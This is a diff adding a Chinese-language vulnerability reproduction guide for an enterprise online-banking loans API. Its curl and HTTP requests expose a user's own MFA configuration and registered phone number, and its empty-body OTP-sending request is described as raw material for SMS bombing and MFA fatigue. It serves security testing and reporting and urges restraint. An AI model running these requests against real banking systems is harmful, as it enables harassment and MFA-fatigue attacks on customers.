@@ -1,0 +1,121 @@
+# OBE prestamos BFF — MFA 控制面认证后信息泄露 + 空体 OTP 下发
+
+## 0. 前置
+- OBE 企业网银 SPA，模块 BFF 前缀 `/obe/modulos/<modulo>/api/v1.0/`
+- 一枚有效企业 Bearer（任意合法企业账号即可，无需管理员）
+- 必需静态头：`X-Canal: OBE`、`X-Usuario: PRESTAMOS`
+- 环境：`curl --noproxy '*'` 或 `requests.Session().trust_env=False`（挂代理会拿代理页，造出假 200）
+- 限速 ≥2s/请求
+
+## 1. 取 Bearer
+
+```http
+POST /obe/api/token/tokenDeSesion HTTP/1.1
+Host: <HOST>
+Content-Type: application/json
+
+{"usuario":"<USER>","contrasenia":"<PASS>"}
+```
+
+```
+200
+{"token":"eyJhbGciOiJIUzI1NiJ9...."}
+```
+
+JWT payload 含 `idPersonaUsuario`、`cuitEmpresaSeleccionada`——用来证明这枚 token 代表的主体（后续 `mbt_<id>` 会与之对应）。
+
+## 2. 基线（必须先跑，否则后面全是误判）
+
+```bash
+# 只带三头、无 Bearer
+curl -sS --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' \
+  "https://<HOST>/obe/modulos/prestamos/api/v1.0/mfa/status" \
+  -H "X-Canal: OBE" -H "X-Usuario: PRESTAMOS"
+# 期望 400 0
+
+# 无效 Bearer
+curl -sS --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' \
+  "https://<HOST>/obe/modulos/prestamos/api/v1.0/mfa/status" \
+  -H "X-Canal: OBE" -H "X-Usuario: PRESTAMOS" -H "Authorization: Bearer AAAA"
+# 期望 401 0
+```
+
+基线不是 400/401 → 头集或路径不对，不要继续。
+
+## 3. 读 MFA 档位 / 软令牌 / CDA 状态
+
+```bash
+TOKEN='eyJ...'
+BASE="https://<HOST>/obe/modulos/prestamos/api/v1.0"
+H=(-H "X-Canal: OBE" -H "X-Usuario: PRESTAMOS" -H "Authorization: Bearer $TOKEN")
+
+curl -sS --noproxy '*' "${H[@]}" "$BASE/mfa/status"
+curl -sS --noproxy '*' "${H[@]}" "$BASE/soft-token"
+curl -sS --noproxy '*' "${H[@]}" "$BASE/cda"
+```
+
+实测回显（已脱敏）：
+
+```
+GET /mfa/status
+200 {"mfa":"SOFT_TOKEN","status":"ENROLADO_SOFT_TOKEN",
+     "message":"El usuario enrolado en Soft token, solicite que se valide con soft token."}
+
+GET /soft-token
+200 {"identificador":"mbt_<ID_PERSONA_USUARIO>","bloqueado":false}
+
+GET /cda
+200 {"bloqueado":false,"contingencia":false,"enrolado":true}
+```
+
+要点：
+- `identificador` 的形态是 `mbt_<idPersonaUsuario>`，与 JWT 里的 `idPersonaUsuario` 一致 → 软令牌标识可预测，不是随机秘密。
+- 三个接口都不返回任何种子/OTP 本身，价值在于「账户持有人 MFA 配置画像」+ 主体确认。
+
+## 4. OTP 下发原语（**会真实发送短信，只发一次**）
+
+```http
+POST /obe/modulos/prestamos/api/v1.0/cda/token HTTP/1.1
+Host: <HOST>
+Content-Type: application/json
+X-Canal: OBE
+X-Usuario: PRESTAMOS
+Authorization: Bearer <TOKEN>
+
+{}
+```
+
+```
+200
+{"destinatario":"<REGISTERED_MOBILE>","identificador":"<CHALLENGE_ID>","respuesta":"ENVIADO"}
+```
+
+- 请求体传空 JSON `{}` 即被接受：不需要 `mfa` 档位、不需要 `identificador`、不需要既有挑战号，没有任何前置校验。
+- 响应明文回吐注册手机号（PII）与挑战号；`respuesta:ENVIADO` 即判定成立。
+- 响应**不含** OTP 本身——这条不是「读码接管」，而是「无参数触发下发」：短信轰炸 / OTP 疲劳（MFA fatigue）的原料。重复发送的频控未测，默认按有频控处理，不要连发。
+
+## 5. 判据
+
+| 现象 | 结论 |
+|---|---|
+| `mfa/status` 返回 `mfa`+`status` 且 `soft-token` 返回 `identificador=mbt_<id>` | MFA 配置面认证后泄露成立 |
+| `cda/token` 空体回 `respuesta:ENVIADO` + 明文手机号 | 无参数 OTP 下发成立 |
+| `mfa/status` 200 但 `mfa` 不是 SOFT_TOKEN | 业务状态不同，非漏洞消失（该企业未入软令牌） |
+| 任何一步返回代理页 HTML / 200 但无 JSON | 走了系统代理，加 `--noproxy '*'` 重跑 |
+
+## 6. 主体边界（重要，避免误报成 IDOR）
+
+对照实验（全部返回逐字节相同结果）：
+- `X-Usuario: 999999999`
+- `?id_persona=<另一客户>`
+- `?cuit=<另一企业>`
+
+→ 服务端始终按 Bearer 解析出的主体返回，**不存在**横向读取他人 MFA 配置的能力。对外的准确定性是：认证后对「Bearer 主体自身」的 MFA 配置与注册手机号明文暴露 + 无需挑战参数的自身 OTP 下发原语。
+
+## 7. 失败排查
+
+1. 400/0B：缺 `X-Canal: OBE` 或 `X-Usuario: PRESTAMOS`
+2. 401/0B：Bearer 过期/无效；或误用了个人端（OBI）的 `X-Canal: obi` / `X-Usuario: fe-usuarios`
+3. 404/0B：模块名写错；该实例也存在 `api/v1` 与 `api/v1.0` 两种写法，先试 `v1.0` 再试 `v1`
+4. 假 200（HTML 代理页）：`--noproxy '*'` / `trust_env=False`
+5. 429：触到频控，退避，不要用连发去「确认」漏洞
